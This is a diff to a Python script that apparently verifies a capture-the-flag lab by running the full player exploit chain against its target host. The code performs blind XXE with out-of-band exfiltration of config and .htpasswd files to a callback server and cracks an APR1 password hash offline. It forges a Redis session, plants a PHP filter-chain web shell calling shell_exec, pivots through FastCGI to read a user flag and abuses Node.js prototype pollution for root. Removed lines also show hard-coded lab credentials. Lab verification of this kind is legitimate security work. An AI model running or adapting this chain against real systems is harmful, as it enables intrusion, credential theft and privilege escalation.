@@ -28,7 +28,6 @@ CALLBACK_PORT = 8001
 EXPECTED_WEB = os.environ["EXPECTED_WEB_FLAG"]
 EXPECTED_USER = os.environ["EXPECTED_USER_FLAG"]
 EXPECTED_ROOT = os.environ["EXPECTED_ROOT_FLAG"]
-REDIS_PASSWORD = os.environ.get("REDIS_PASSWORD", "COLLECTR3D1SPASS")
 
 
 def check(condition: bool, message: str) -> None:
@@ -200,8 +199,8 @@ def register_internal_api_user(session: requests.Session) -> tuple[str, str]:
     return username, password
 
 
-def trigger_xxe(session: requests.Session, server: ThreadingHTTPServer) -> str:
-    CallbackState.file_path = "/var/www/collect/public/config.php"
+def read_file_via_xxe(session: requests.Session, server: ThreadingHTTPServer, file_path: str) -> str:
+    CallbackState.file_path = file_path
     CallbackState.data = None
     CallbackState.event.clear()
     xml = (
@@ -213,24 +212,45 @@ def trigger_xxe(session: requests.Session, server: ThreadingHTTPServer) -> str:
     )
     response = session.post(BASE + "/api", data={"manage_api": xml}, timeout=20)
     check(response.status_code == 200, "XML API accepts the request containing the external DTD")
-    check(CallbackState.event.wait(10), "PHP XML parser performs the out-of-band entity request")
+    check(CallbackState.event.wait(10), f"PHP XML parser performs OOB entity resolution for {file_path}")
     decoded = base64.b64decode(CallbackState.data).decode("utf-8", "replace")
-    check("COLLECT_DB_PASS" in decoded and "COLLECT_ADMIN_TOKEN" in decoded,
-          "XXE discloses the real Collect configuration file")
+    check(bool(decoded), f"XXE returns non-empty content for {file_path}")
     return decoded
 
 
-def reuse_redis_session(session: requests.Session) -> str:
+def crack_developer_basic_auth(htpasswd: str) -> tuple[str, str]:
+    line = next((item.strip() for item in htpasswd.splitlines() if item.strip()), "")
+    username, separator, encoded = line.partition(":")
+    check(bool(separator) and encoded.startswith("$apr1$"), "XXE discloses an Apache APR1 Basic Auth hash")
+    parts = encoded.split("$")
+    check(len(parts) == 4 and parts[1] == "apr1", "Developer password hash uses Apache APR1/MD5 crypt")
+    salt = parts[2]
+    with open("/tests/passwords.txt", encoding="utf-8") as candidates:
+        for candidate in candidates:
+            password = candidate.strip()
+            if not password:
+                continue
+            result = subprocess.run(
+                ["openssl", "passwd", "-apr1", "-salt", salt, password],
+                text=True, capture_output=True, check=True, timeout=5
+            )
+            if result.stdout.strip() == encoded:
+                check(True, "Offline wordlist recovery obtains the developer Basic Auth password")
+                return username, password
+    raise AssertionError("developer Basic Auth hash was not recovered with the supplied test wordlist")
+
+
+def reuse_redis_session(session: requests.Session, redis_password: str, developer_auth: tuple[str, str]) -> str:
     session_id = session.cookies.get("PHPSESSID")
     key = "PHPREDIS_SESSION:" + session_id
     result = subprocess.run([
-        "redis-cli", "-h", "pollution-target", "-p", "6379", "-a", REDIS_PASSWORD,
+        "redis-cli", "-h", "pollution-target", "-p", "6379", "-a", redis_password,
         "SET", key, "auth|b:1;"
     ], text=True, capture_output=True, timeout=10)
     check(result.returncode == 0 and "OK" in result.stdout, "Redis session record is modified")
     response = requests.get(
         DEVELOPERS + "/index.php?page=home",
-        auth=("developers_group", "r0cket"),
+        auth=developer_auth,
         cookies={"PHPSESSID": session_id},
         timeout=15
     )
@@ -242,7 +262,7 @@ def reuse_redis_session(session: requests.Session) -> str:
 
 FILTER_CHAIN = None
 
-def run_www_command(session_id: str, command: str) -> str:
+def run_www_command(session_id: str, command: str, developer_auth: tuple[str, str]) -> str:
     global FILTER_CHAIN
     if FILTER_CHAIN is None:
         code = "<?=shell_exec($_GET[0])?>"
@@ -251,7 +271,7 @@ def run_www_command(session_id: str, command: str) -> str:
     response = requests.get(
         DEVELOPERS + "/index.php",
         params={"page": FILTER_CHAIN, "0": command},
-        auth=("developers_group", "r0cket"),
+        auth=developer_auth,
         cookies={"PHPSESSID": session_id},
         timeout=40
     )
@@ -259,8 +279,8 @@ def run_www_command(session_id: str, command: str) -> str:
     return response.text
 
 
-def get_www_data_shell(session_id: str) -> None:
-    output = run_www_command(session_id, "id")
+def get_www_data_shell(session_id: str, developer_auth: tuple[str, str]) -> None:
+    output = run_www_command(session_id, "id", developer_auth)
     check("uid=33(www-data)" in output, "PHP filter-chain inclusion executes as www-data")
 
 
@@ -275,7 +295,7 @@ def ssh_args(key_path: str) -> list[str]:
     ]
 
 
-def run_victor_php(session_id: str, php_code: str) -> str:
+def run_victor_php(session_id: str, php_code: str, developer_auth: tuple[str, str]) -> str:
     payload_b64 = base64.b64encode(php_code.encode()).decode()
     bash_script = (
         "PAYLOAD_B64=" + shlex.quote(payload_b64) + "\n"
@@ -291,7 +311,7 @@ def run_victor_php(session_id: str, php_code: str) -> str:
         + "/usr/bin/cgi-fcgi -bind -connect 127.0.0.1:9000"
     )
     remote_command = "bash -c " + shlex.quote(bash_script)
-    output = run_www_command(session_id, remote_command)
+    output = run_www_command(session_id, remote_command, developer_auth)
     if "TTP_FASTCGI_UID=" not in output and "TTP_NODE_STATUS=" not in output:
         print("DEBUG FastCGI response tail:", output[-1800:], flush=True)
     check("Content-type:" in output or "Status:" in output,
@@ -299,21 +319,21 @@ def run_victor_php(session_id: str, php_code: str) -> str:
     return output
 
 
-def verify_victor_fastcgi(session_id: str) -> None:
+def verify_victor_fastcgi(session_id: str, developer_auth: tuple[str, str]) -> None:
     php_code = (
         "<?php "
         "echo '\\nTTP_FASTCGI_UID=' . posix_geteuid() . '\\n'; "
         "echo 'TTP_USER_FLAG=' . trim(file_get_contents('/home/victor/user.txt')) . '\\n'; "
         "?>"
     )
-    output = run_victor_php(session_id, php_code)
+    output = run_victor_php(session_id, php_code, developer_auth)
     check("TTP_FASTCGI_UID=1002" in output,
           "FastCGI executes PHP code in the victor UID context")
     check("TTP_USER_FLAG=" + EXPECTED_USER in output,
           "Victor FastCGI context reads the fixed User Flag")
 
 
-def exploit_node_prototype_pollution(session_id: str, api_user: str, api_password: str, db_password: str) -> None:
+def exploit_node_prototype_pollution(session_id: str, api_user: str, api_password: str, db_password: str, developer_auth: tuple[str, str]) -> None:
     db_password_php = db_password.replace("\\", "\\\\").replace("'", "\\'")
     api_user_php = api_user.replace("\\", "\\\\").replace("'", "\\'")
     api_password_php = api_password.replace("\\", "\\\\").replace("'", "\\'")
@@ -331,7 +351,7 @@ def exploit_node_prototype_pollution(session_id: str, api_user: str, api_passwor
         "echo 'TTP_JWT_READY='.(filesize('/tmp/pollution-api.jwt')>0?'yes':'no');"
         "?>"
     )
-    login_output = run_victor_php(session_id, login_php)
+    login_output = run_victor_php(session_id, login_php, developer_auth)
     check("TTP_JWT_READY=yes" in login_output,
           "Victor context promotes the internal API account and obtains an administrator JWT")
 
@@ -353,7 +373,7 @@ def exploit_node_prototype_pollution(session_id: str, api_user: str, api_passwor
         "echo 'TTP_NODE_STATUS='.$s.';TTP_NODE_BODY='.base64_encode((string)$r);"
         "?>"
     )
-    send_output = run_victor_php(session_id, send_php)
+    send_output = run_victor_php(session_id, send_php, developer_auth)
     check("TTP_NODE_STATUS=200" in send_output,
           "Victor-context PHP request reaches the loopback Node API and submits the polluted message")
 
@@ -366,7 +386,7 @@ def exploit_node_prototype_pollution(session_id: str, api_user: str, api_passwor
     )
     proof = ""
     for _ in range(30):
-        proof = run_victor_php(session_id, proof_php)
+        proof = run_victor_php(session_id, proof_php, developer_auth)
         if "TTP_ROOT_PROOF=" in proof and "PENDING" not in proof:
             break
         time.sleep(1)
@@ -387,21 +407,27 @@ def main() -> None:
         promote_collect_account(account, role_token)
         api_user, api_password = register_internal_api_user(account)
 
-        print("[2/6] Blind XXE and source disclosure", flush=True)
-        disclosed_config = trigger_xxe(account, server)
+        print("[2/6] Blind XXE, source disclosure and credential recovery", flush=True)
+        disclosed_config = read_file_via_xxe(account, server, "/var/www/collect/public/config.php")
         db_match = re.search(r"COLLECT_DB_PASS\s*=\s*['\"]([^'\"]+)['\"]", disclosed_config)
+        redis_match = re.search(r"auth=([^'\"]+)", disclosed_config)
         check(db_match is not None, "XXE-disclosed configuration contains the database credential")
+        check(redis_match is not None, "XXE-disclosed configuration contains the Redis credential")
         db_password = db_match.group(1)
+        redis_password = redis_match.group(1)
+
+        htpasswd = read_file_via_xxe(account, server, "/var/www/developers/public/.htpasswd")
+        developer_auth = crack_developer_basic_auth(htpasswd)
 
         print("[3/6] Redis-backed session manipulation", flush=True)
-        session_id = reuse_redis_session(account)
+        session_id = reuse_redis_session(account, redis_password, developer_auth)
 
         print("[4/6] PHP filter chain and FastCGI pivot", flush=True)
-        get_www_data_shell(session_id)
-        verify_victor_fastcgi(session_id)
+        get_www_data_shell(session_id, developer_auth)
+        verify_victor_fastcgi(session_id, developer_auth)
 
         print("[5/6] Node.js prototype pollution", flush=True)
-        exploit_node_prototype_pollution(session_id, api_user, api_password, db_password)
+        exploit_node_prototype_pollution(session_id, api_user, api_password, db_password, developer_auth)
 
         print("[6/6] Full-chain acceptance", flush=True)
         print("Pollution complete player-path E2E: PASS", flush=True)
